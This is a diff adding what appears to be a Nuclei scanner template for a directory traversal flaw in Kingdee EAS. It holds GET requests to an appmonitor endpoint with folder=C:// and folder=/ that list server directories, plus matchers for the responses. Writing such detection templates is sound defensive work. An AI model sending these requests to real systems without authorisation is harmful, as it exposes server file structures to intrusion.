@@ -1,0 +1,30 @@
+id: kingdee-eas-directory-traversal
+info:
+  name: Kingdee EAS - Local File Inclusion
+  severity: high
+  tags:
+  - kingdee
+  - lfi
+  - traversal
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/appmonitor/protected/selector/server_file/files?folder=C://&suffix='
+  - '{{BaseURL}}/appmonitor/protected/selector/server_file/files?folder=/&suffix='
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '{"name":"Windows","path":"C:\\\\Windows","folder":true}'
+    - '{"name":"root","path":"/root","folder":true}'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
